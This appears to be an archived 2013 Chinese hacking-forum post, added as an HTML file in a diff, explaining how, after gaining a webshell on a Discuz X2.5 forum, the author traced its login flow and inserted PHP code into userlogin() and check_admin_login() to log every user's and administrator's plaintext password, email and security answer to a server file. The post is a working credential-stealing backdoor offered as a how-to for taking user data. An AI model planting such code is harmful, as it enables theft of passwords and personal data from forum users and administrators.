@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>教你截获dz2.5的用户明文密码、管理员明文密码、邮箱、登录问答</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>教你截获dz2.5的用户明文密码、管理员明文密码、邮箱、登录问答</h1>
+
+<div class="meta">
+
+作者：loversorry
+
+<br>
+
+发布时间：2013-06-28 23:13:14
+
+<br>
+
+浏览：7154
+
+&nbsp;&nbsp;
+
+评论：22
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">教你截获dz2.5的用户明文密码、管理员明文密码、邮箱、登录问答</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-06-28 23:13:14</span>
+<span class="meta_comments"><a href="articles-23344.html#comments">22</a></span>
+                        <span class="meta_author"><a href="members-profile-6294.html" title="loversorry" rel="author" class="article-meta-data"><i class="fa fa-user"></i>loversorry</a></span>
+                        <span class="meta_eyes">7154</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+这是去年做的一些笔记，现在整理发出来。希望对大家有帮助。<br>
+广告下：现如今又碰到个问题，请大家援手：<a href="https://www.t00ls.com/thread-23338-1-1.html" target="_blank">https://www.t00ls.com/thread-23338-1-1.html</a><br>
+<br>
+<br>
+---------------------------------------------正文开始-----------------------------------------------------------------<br>
+<br>
+临时碰到的问题，这里先做下记录，备以后查用。<br>
+最近碰到个discuz X2.5论坛，通过旁注拿到了webshell，但目标是要拿到这个discuz论坛的用户资料（包括密码）。初步想法是在discuz的代码里动下手脚，找到用户登录成功代码，然后加段代码将成功认证的用户密码等信息写到一个文件上去。下面逐步作记录。<br>
+<br>
+第一个任务是截取论坛用户成功认证的登录密码。版本：discuz X2.5最新版<br>
+----begin---------------------------------------------------------------------------------------------------------------------<br>
+搭建环境完毕，用admin正常用户登录，抓个包看看：<br>
+POST /bbs/member.php?mod=logging&amp;action=login&amp;loginsubmit=yes&amp;infloat=yes&amp;lssubmit=yes&amp;inajax=1<br>
+内容：<br>
+fastloginfield=username&amp;username=admin&amp;password=admin888&amp;quickforward=yes&amp;handlekey=ls<br>
+先从member.php开始看。三个核心的基础类：<br>
+------------------------------------------------------------------------------------------------------------------------------<br>
+基类：discuz_base(source\class\discuzz\discuz_base.php)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;虚类，定义一些基础操作：get,set,call等<br>
+|<br>
+|&nbsp;&nbsp;discuz_application继承discuz_base<br>
+|<br>
+discuz_application(source\class\discuzz\discuz_application.php)&nbsp; &nbsp; 核心：环境变量、数据库、设置、用户设置、输入过滤、输出等<br>
+|<br>
+| 虽然不是继承，但其直接由discuz_application生成：self::$_app = discuz_application::instance();<br>
+|<br>
+core(source\class\class_core.php)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 再做一些封装，导入一些需要的库<br>
+------------------------------------------------------------------------------------------------------------------------------<br>
+一开始不要绕进这些类去，大概看下结构后，还是顺着主脉络走：<br>
+$discuz = C::app();&nbsp; &nbsp;#建core类<br>
+$discuz-&gt;init();&nbsp; &nbsp;&nbsp; &nbsp;#调用了discuz_application的init()，初始化了user、db、session等大量东西<br>
+<br>
+之后require了三个文件：<br>
+require libfile('function/member');&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;#/source/function/function_member.php，关键函数userlogin()<br>
+require libfile('class/member');&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;#/source/class/class_member.php，关键函数on_login()，on_login()经大量验证后最终调用userlogin()<br>
+require /source/module/member/member_'.$mod.'.php';&nbsp; &nbsp;&nbsp; &nbsp; #/source/module/member/member_logging.php，调用class_member的on_login()<br>
+<br>
+这里的关键在member_logging.php，是用户认证的启动代码<br>
+<br>
+$ctl_obj = new logging_ctl(); #new了一个class_member对象，DISCUZ_ROOT/source/class/class_member.php<br>
+$ctl_obj-&gt;setting = $_G['setting'];<br>
+$method = 'on_'.$_GET['action'];<br>
+$ctl_obj-&gt;template = 'member/login';<br>
+$ctl_obj-&gt;$method(); #调用class_member的on_login()<br>
+<br>
+所以，用户的认证代码在/source/class/class_member.php的on_login()。<br>
+理下脉络：<br>
+------------------------------------------------------------------------------------------------------------------------------<br>
+member.php-&gt;member_logging.php-&gt;class_member的on_login()<br>
+------------------------------------------------------------------------------------------------------------------------------<br>
+on_login()中，经过大量验证后，调用了source/function/function_member.php的userlogin()函数：<br>
+$result = userlogin($_GET['username'], $_GET['password'], $_GET['questionid'], $_GET['answer'], $this-&gt;setting['autoidselect'] ? 'auto' : $_GET['loginfield'], $_G['clientip']);<br>
+<br>
+userlogin又继续调用uc的uc_user_login（\uc_client\client.php） <br>
+$return['ucresult'] = uc_user_login(addslashes($username), $password, $isuid, 1, $questionid, $answer, $ip);<br>
+<br>
+uc_user_login实际是调用了用户自定义函数的宏UC_API_FUNC，后面是这个用户自定义函数的参数：<br>
+$return = call_user_func(UC_API_FUNC, 'user', 'login', array('username'=&gt;$username, 'password'=&gt;$password, 'isuid'=&gt;$isuid, 'checkques'=&gt;$checkques, 'questionid'=&gt;$questionid, 'answer'=&gt;$answer));<br>
+<br>
+宏UC_API_FUNC在\uc_client\client.php中定义为：<br>
+define('UC_API_FUNC', UC_CONNECT == 'mysql' ? 'uc_api_mysql' : 'uc_api_post');<br>
+<br>
+uc_api_mysql也在\uc_client\client.php中定义，uc_api_mysql($model, $action, $args=array())，所以最终相当于调用了：<br>
+uc_api_mysql（user,login,('username'=&gt;$username, 'password'=&gt;$password, 'isuid'=&gt;$isuid, 'checkques'=&gt;$checkques, 'questionid'=&gt;$questionid, 'answer'=&gt;$answer))）；<br>
+<br>
+而uc_api_mysql最终是调用uc_clinet/control/user.php的on_login()函数：<br>
+return $uc_controls[$model]-&gt;$action($args);#调用uc_clinet/control/user.php中的on_login()<br>
+<br>
+至此进入了最底层的用户认证核心函数，回溯下主脉络<br>
+-------------------------------------------------------------------------------------------------------------------------------<br>
+member.php -&gt; member_logging.php -&gt; class_member（on_login()） -&gt; function_member.php的userlogin() -&gt; client.php（uc_user_login()）<br>
+-&gt; call_user_func(UC_API_FUNC) -&gt; uc_api_mysql() -&gt; uc_clinet/control/user.php（on_login()）<br>
+-------------------------------------------------------------------------------------------------------------------------------<br>
+<br>
+从uc_clinet/control/user.php的on_login()获得几个信息：<br>
+1、其又调用了uc_clinet/model/user.php的get_user_by_username($username)，这个函数最终封装了数据库查询；<br>
+2、discuz用户密码加密的方式为：md5(md5(password).$user['salt'])，其中的salt由substr(uniqid(rand()), -6)生成（取了随机数转换为微秒的末尾6位）。每个用户的salt都存在uc的member表中。<br>
+3、on_login()最后返回：array($status, $user['username'], $password, $user['email'], $merge)，其中的$status是关键，成功认证的，这个$status就是用户uid，否则是负数。<br>
+<br>
+至此整个认证分析流程走完。下面的工作就比较简单了，选择适当的节点，把成功认证的用户信息写到一个服务器文件中。<br>
+可选的地方非常多，随手挑一个节点：source/function/function_member.php的userlogin()。看具体代码：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/1306282309ca2279621f8cf1d4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/1306282309ca2279621f8cf1d4.png" class="size-full visible animated" width="480px"></a></div><br>
+登录完成后，程序检测返回数组中的sataus是否为合法的用户uid，是就登录成功。所以在以上代码片段的第57行插入写服务器文件代码即可。<br>
+随便列一段插入的代码：<br>
+#---------------------------------------------------------code--------------------------------------------------------------------------------<br>
+$loversorry=$tmp['uid'].'|'.$tmp['username'].'|'.$password.'|'.$tmp['email'].'|'.$questionid.'|'.$answer.'|'.date('Y-m-d H:i:s',time()).'|'.$ip;<br>
+$fp=fopen(DISCUZ_ROOT.'./source/loversorry.php','a+');<br>
+fputs($fp,$loversorry);<br>
+fclose($fp);<br>
+#---------------------------------------------------------code--------------------------------------------------------------------------------<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/130628231035d8879d47e15453.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/130628231035d8879d47e15453.png" class="size-full visible animated" width="480px"></a></div><br>
+测试比较成功，仅记录成功登录的用户信息。<br>
+<br>
+<br>
+下面进入第二个任务，在服务器上单独再写个文件，只记录成功认证的管理员用户信息。<br>
+----begin---------------------------------------------------------------------------------------------------------------------<br>
+经过上面的分析，接下来的工作应该比较简单了。还是走老路子，管理员账户登录后，点管理中心，然后截个包看看：<br>
+<br>
+----admin.php抓包-------------------------------------------------------------------------------------------------------------<br>
+POST /bbs/admin.php? HTTP/1.1<br>
+<br>
+Cookie: IvGn_2132_auth=4dfdu3TI9rhGBlQUg1Jcr7aSeYa9odVMel4nO%2BiLwLZFI1zY5458zA8fHZxA%2B0Gz%2BsB8rs%2BTBJlHodlqqubF; IvGn_2132_sid=k6Oyks; IvGn_2132_saltkey=mVSQqAFp; IvGn_2132_lastvisit=1346566711; IvGn_2132_lastact=1346675125%09admin.php%09; IvGn_2132_ulastactivity=ffb5EwgsIOdAWKb8EH01C49rIXhRNV54qFnLJ1AQZ2gNspuWk8Gq; IvGn_2132_lastcheckfeed=1%7C1346675022; IvGn_2132_sendmail=1; IvGn_2132_nofavfid=1; IvGn_2132_onlineusernum=1<br>
+<br>
+sid=k6Oyks&amp;frames=yes&amp;admin_password=admin888&amp;admin_questionid=0&amp;admin_answer=&amp;submit=%E6%8F%90%E4%BA%A4<br>
+----admin.php抓包-------------------------------------------------------------------------------------------------------------<br>
+<br>
+由于在登录管理中心的时候，没有输入用户名，所以我把cookie内容也附上，可以看出cookie中也没有用户名，所以判断用户名肯定是存在之前认证的全局变量里了，打开admin.php开始分析。<br>
+有了前期的基础，看起来就比较简单了，直接锁定到27行处：<br>
+$admincp = new discuz_admincp();<br>
+$admincp-&gt;core&nbsp;&nbsp;= &amp; $discuz;<br>
+$admincp-&gt;init();<br>
+再往下面看看，没有什么实质内容了，基本可以判断核心认证应该在discuz_admincp（source\class\discuz\discuz_admincp.php）这个类中。<br>
+果然不出所料，管理中心认证的水龙头就由$admincp-&gt;init()开启。下面直接列出脉络了：<br>
+-------------------------------------------------------------------------------------------------------------------------------<br>
+admin.php（discuz_admincp-&gt;init()） -&gt; discuz_admincp.php（check_cpaccess()） -&gt; discuz_admincp.php（check_admin_login()） -&gt; <br>
+\uc_client\client.php（uc_user_login()）<br>
+-------------------------------------------------------------------------------------------------------------------------------<br>
+不出所料，果然殊途同归了，又到了\uc_client\client.php（uc_user_login()），下面就没有必要再继续分析了。直接在discuz_admincp.php的check_admin_login()中加以下代码就行了。<br>
+#---------------------------------------------------------code--------------------------------------------------------------------------------<br>
+$himylife=$this-&gt;adminuser['uid'].'|'.$this-&gt;core-&gt;var['username'].'|'.$_POST['admin_password'].'|'.$_POST['admin_questionid'].'|'.$_POST['admin_answer'].'|'.date('Y-m-d H:i:s',time()).'|'.$this-&gt;core-&gt;var['clientip'];<br>
+$fp=fopen(DISCUZ_ROOT.'./source/admin.php','a+');<br>
+fputs($fp,$himylife."\r\n");<br>
+fclose($fp);<br>
+#---------------------------------------------------------code----------------------------------<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/13062823120703e91c497b227b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/13062823120703e91c497b227b.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这里有两个注意点：<br>
+1、直接加在$ucresult[0] &gt; 0之后，因$ucresult[0]就是用户uid，用户认证错误，这里的uid会被赋为负值，参照前面的分析。<br>
+2、用户名信息直接从全局变量$this-&gt;core-&gt;var['username']中提取。其他没有什么新意。<br>
+<br>
+这个步骤测试结果也很理想。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/94_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6294.html"><span>loversorry</span></a><span class="posts">22篇文章</span><span class="posts">574篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
